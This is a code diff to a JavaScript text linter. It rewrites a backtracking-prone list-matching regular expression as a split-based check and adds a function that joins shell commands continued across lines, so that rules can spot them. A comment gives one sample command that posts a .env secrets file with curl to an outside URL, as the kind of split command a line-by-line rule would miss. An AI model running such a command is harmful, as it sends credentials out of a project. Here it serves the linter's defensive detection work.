@@ -102,8 +102,22 @@ export function quoted(text, at, length) {
    items between them, after a colon ("No buzzwords: elevate, seamless, effortless, supercharge"), or five or more
    of them with no colon. Ad copy can say "elevate, supercharge and unleash your workflow", so three in a sentence
    still count. Returns the hits to keep. */
+const LIST_SEP = /[,;/]|\bor\b|\band\b/i;
+/* whether the text between two hits is a run of short list items: it starts and ends with a separator, give or take
+   spaces and quotes, and holds at most three words between one separator and the next. It is split, not matched
+   with one regular expression: that one took "and" as a separator or as a word, so a line of " and and and" had
+   3^n readings and 90 characters of it hung the run. */
+export function listGap(between) {
+  const parts = between.split(LIST_SEP);
+  if (parts.length < 2) return false;
+  return parts.every((p, i) => {
+    if (/[^\s"“”*_`\w'’-]/.test(p)) return false;
+    const words = p.split(/[\s"“”*`]+/).filter((w) => /[^_]/.test(w)).length;
+    return words <= (i === 0 || i === parts.length - 1 ? 0 : 3);
+  });
+}
+
 export function dropWordLists(text, found) {
-  const item = /^[\s"“”*_`]*(?:(?:,|;|\/|\bor\b|\band\b)[\s"“”*_`]*(?:[\w'’-]+[\s"“”*_`]*){0,3})*(?:,|;|\/|\bor\b|\band\b)[\s"“”*_`]*$/i;
   const drop = new Set();
   let run = [];
   const lineStart = (at) => text.lastIndexOf('\n', at - 1) + 1;
@@ -114,11 +128,34 @@ export function dropWordLists(text, found) {
   for (const h of found) {
     const prev = run[run.length - 1];
     const between = prev ? text.slice(prev.at + prev.snippet.length, h.at) : null;
-    if (prev && !between.includes('\n') && item.test(between)) run.push(h);
+    if (prev && !between.includes('\n') && listGap(between)) run.push(h);
     else { close(); run = [h]; }
   }
   close();
   return found.filter((h) => !drop.has(h));
+}
+
+/* the lines of a text, as [{ at, line }], then each command that runs over several lines as one more, { at, end, line }: a shell joins a line that ends in a backslash with the next, and carries on after a
+   | or && at the end of a line (a Markdown table row, which starts with a |, doesn't count). A rule that reads
+   commands a line at a time would miss
+     curl -d @.env \
+       https://example.com/collect
+   A joined command stops at MAX_JOINED characters, so a file can't be made into one endless line. */
+const MAX_JOINED = 20000;
+const CARRIES_ON = /(?:^|[^\\])(?:\\\\)*\\$|^(?!\s*\|).*(?:\||&&)\s*$/;
+export function commandLines(text) {
+  const lines = [], joined = [];
+  let at = 0, open = null;
+  for (const line of text.split('\n')) {
+    lines.push({ at, line });
+    const more = CARRIES_ON.test(line.slice(-MAX_JOINED)), body = more ? line.replace(/\\$/, ' ') : line;
+    if (open) { if (open.line.length < MAX_JOINED) open.line += ' ' + body.trim(); if (!more) { joined.push({ ...open, end: at + line.length + 1 }); open = null; } }
+    else if (more) open = { at, line: body };
+    at += line.length + 1;
+    if (open) open.end = at;
+  }
+  if (open) joined.push(open);
+  return [...lines, ...joined];
 }
 
 /* --fix helpers. Each returns { text, count }. */
